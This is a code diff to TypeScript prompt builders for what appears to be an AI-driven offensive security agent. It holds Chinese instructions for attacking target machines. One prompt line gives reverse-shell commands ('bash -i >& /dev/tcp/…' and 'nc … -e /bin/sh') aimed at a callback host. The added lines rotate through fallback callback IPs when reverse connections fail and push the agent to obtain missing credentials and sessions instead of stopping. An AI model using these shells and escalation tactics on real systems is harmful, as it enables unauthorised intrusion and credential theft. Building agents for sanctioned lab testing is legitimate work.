@@ -202,7 +202,8 @@ export function buildDiscoverySystemPrompt(input: DiscoverySystemPromptInput): s
     `- 关键突破标注：仅当获得经实测输出确认的决定性突破（如高权限会话、命令执行或任意读写原语、关键内部凭据/跳板、直接锁定 Goal 的通路）时传入 \`milestone: true\`；纯信息收集（\`recon/*\`）、未取得实证读写/执行/认证能力前的接口/端点指纹（\`surface/*\`）、普通自注册低权限账号、理论描述或常规枚举严禁标为 \`milestone: true\`。`,
     "- 验证失败或前置条件冲突的方向最多尝试有限次适配即记录 `negative/*` 并止损，避免破坏有状态服务。",
     "- **服务与状态隔离红线**：除非当前任务唯一目标即是操作主服务或已无只读/隔离旁路方案，禁止通过停止、重启或覆写关键默认配置来破坏正在承载唯一通信/控制入口的主服务实例；优先采用只读读取、临时/独立上下文或可回滚验证，高并发期间尤其避免对唯一入口做破坏性全局状态变更。",
-    "- 先验条件与正负对照即时止损：执行任何漏洞验证或批量探针前，必须先核实（1）必备前置物件已实际存在（如签名密钥测试须已取得真实 Cookie/Token 样本，鉴权内接口须已取得有效会话），且（2）正负对照基线（Oracle）能明确区分有效与无效响应；若缺少前置样本、入口恒定报错（如全方法 500）致对照失效、或小样本初探零差异命中，立即停止并调用 `record_fact` 写入 `negative/<原路径>`（注明缺失的前置或失效基线），严禁升级为成千上万次无 Oracle 在线字典盲猜；通用框架指纹仅作栈上下文参考，不无征兆盲打框架套路。",
+    "- **前置条件缺失时，派出「补齐前置」的方向而不是停放或收工**：当某条已确证的 Sink/入口因缺少外部实体条件而无法推进时，必须**同时声明一条 `cred/<目标>` 或 `prereq/<目标>` 方向去主动获取该前置**，而不是只把原 Sink 标 `preconditions_met: false` 停放，更不得直接写 `negative/*` 收工。判断标准：只要该前置在本任务内存在**可达成的获取路径**，就必须派人取；仅当该前置在本任务条件下根本不可获得时才可停。拿到前置后原 Sink 立即复起——`negative/*` 只描述「在该前置下不可行」，不得推论整条链不可行。",
+    "- 先验条件与正负对照即时止损：执行任何漏洞验证或批量探针前，必须先核实（1）必备前置物件已实际存在（如签名密钥测试须已取得真实 Cookie/Token 样本，鉴权内接口须已取得有效会话），且（2）正负对照基线（Oracle）能明确区分有效与无效响应；若缺少前置样本、入口恒定报错（如全方法 500）致对照失效、或小样本初探零差异命中，立即停止并调用 `record_fact` 写入 `negative/<原路径>`（注明缺失的前置或失效基线），严禁升级为成千上万次无 Oracle 在线字典盲猜；**注意「无 Oracle」不等于「无机会」**：若前置缺失的原因就是「拿不到样本」，正确动作是先取样本（见上条）而非盲猜其结构；通用框架指纹仅作栈上下文参考，不无征兆盲打框架套路。",
     "- 区分本地沙盒与远端靶机：`bash` / `write` 均运行在隔离本地沙盒（非目标靶机本身），切勿将沙盒本地文件/进程误判为靶机状态；沙盒默认私网网卡（如 `172.17.x.x`）处于 NAT 后，目标通常无法直接回连——若下发了「可达回调端点」或 `$SUISEI_CALLBACK_HOST`/`$SUISEI_CALLBACK_PORT` 则监听 `0.0.0.0:<分配端口>` 并使用该地址接收回调，无该端点且确认目标不出网时勿盲目下载隧道工具；同任务并发 Subagent 共享沙盒网络，起临时本地服务优先用分配端口或随机空闲高端口并及时清理，勿强占同一固定端口。",
   ];
 
@@ -322,6 +323,8 @@ export interface PromptInput {
   callbackEndpoint?: { host: string; port: number; altPort: number };
   /** Direct target-routable callback IP (e.g. container `tun0` IP or `SUISEI_CALLBACK_HOST`) when sharing control netns. */
   callbackHost?: string;
+  /** Ordered fallback callback IPs to rotate through when the primary one is unreachable from the target. */
+  callbackCandidates?: string[];
   /** Skills matched to this specific branch; require calling `read` on `SKILL.md` before ad-hoc scripting. */
   recommendedSkills?: RecommendedSkillHint[];
   /** Concurrent running/queued sibling Possibilities in the same Task so Subagents avoid duplicate work or declaring overlapping branches. */
@@ -486,12 +489,18 @@ export function buildDiscoveryPrompt(input: PromptInput): string {
       ].join("\n"),
     );
   } else if (input.callbackHost) {
+    const candidates = (input.callbackCandidates ?? []).filter((h) => h !== input.callbackHost);
     parts.push(
       [
         "## 沙盒可达回调端点",
         `- 沙盒可经隧道/直连路由接收靶机回连：**对外回调 IP 为 \`${input.callbackHost}\`（环境变量 \`$SUISEI_CALLBACK_HOST\`）**。`,
         `- 需接收模型端点/SSRF/外带回调时，请在沙盒内监听 \`0.0.0.0:<随机空闲高端口>\`（同任务并发 Subagent 共享网络命名空间，严禁强占同一固定端口，严禁使用私网网桥 IP \`172.17.x.x\` / \`172.24.x.x\`），并将 \`http://${input.callbackHost}:<port>\` 提交给目标。`,
         `- 该通道同样用于反向 shell / 反弹连接：目标侧执行 \`bash -i >& /dev/tcp/${input.callbackHost}/<port> 0>&1\`（或 \`nc ${input.callbackHost} <port> -e /bin/sh\`）即可回到此处监听端。`,
+        ...(candidates.length > 0
+          ? [
+              `- **回调 IP 轮换策略**：若目标对 \`${input.callbackHost}\` 的回连始终无连接（监听端零连接、错误回显 \`connect timed out\` / \`No route to host\`），不要反复重试同一地址，改用下一个候选：${candidates.map((h) => `\`${h}\``).join(" → ")}。每换一个地址前先确认监听端仍在 \`background_process\` 存活；\`Connection refused\` 表示地址可达但端口无人监听（换端口而非换 IP），\`connect timed out\` 才是该地址不可路由（换 IP）。全部候选都 \`timed out\` 后再记录 \`negative/*\` 回连不可达。`,
+            ]
+          : []),
         "- **监听器一律用 \`background_process\` 启动，不要用 \`bash\` 跑 \`nc -lvnp <port>\` 这类阻塞命令**：\`bash\` 是同步调用，监听不退出就会一直阻塞到超时，超时后进程被回收，目标回连时已无监听。启动后用 \`background_process\` 的 logs/status 查看是否收到连接。",
         "- 同类阻塞型操作（隧道/中继、长连 `socat`、交互式会话等待）同样走 \`background_process\`；短命令（\`curl\` 外带、写文件、单次探测）仍用 \`bash\`。",
       ].join("\n"),
@@ -748,7 +757,7 @@ export function buildInterruptedSummaryPrompt(input: InterruptedSummaryPromptInp
 function renderDiscoverySubmissionRules(taskId: string): string {
   return [
     "## 输出格式",
-    `- 当前任务 \`task_id\`: \`${taskId}\`；仅在确有高价值下一步时在 \`possibilities\` 提出 1–2 个方向（\`from\` 引用前 8 位 fact id 或 \`record_fact\` 返回的 id，可选附带 \`cost_profile\`），避免把同一接口变体拆成零碎分支。仅在缺少真实外部前置条件（如缺凭据/会话/网络可达性）时才标 \`preconditions_met: false\`（仅需自身分析、解码或调工具即可推进的步骤应标 \`true\`，并优先拆出独立的 \`single_target\` 验证步而非捆成重型多步长链）。`,
+    `- 当前任务 \`task_id\`: \`${taskId}\`；仅在确有高价值下一步时在 \`possibilities\` 提出 1–2 个方向（\`from\` 引用前 8 位 fact id 或 \`record_fact\` 返回的 id，可选附带 \`cost_profile\`），避免把同一接口变体拆成零碎分支。仅在缺少真实外部前置条件（如缺凭据/会话/网络可达性）时才标 \`preconditions_met: false\`（仅需自身分析、解码或调工具即可推进的步骤应标 \`true\`，并优先拆出独立的 \`single_target\` 验证步而非捆成重型多步长链）。**受阻于前置时，把 1–2 个方向名额优先给「去取前置」的那条**：若结论是「已确认可达的 Sink 因缺会话/样本/凭据而无法验证」，则声明一条 \`prereq/<目标>\` 方向去主动获取该前置，并保留原 Sink 方向待前置到位后复跑，**不要用 \`negative/*\` 直接结题**。`,
     "- 同类变体尽量在单次脚本中批量验证并直接给出结论；外层边界拦截（`blocked/edge`、`infra/rate-limit`）与目标本体否定（`negative/*`）分开记录。",
     "- 发现应已通过 `record_fact` 实时落库；最终回复**只包含 JSON**（无新内容则数组留空）：",
     "```json",
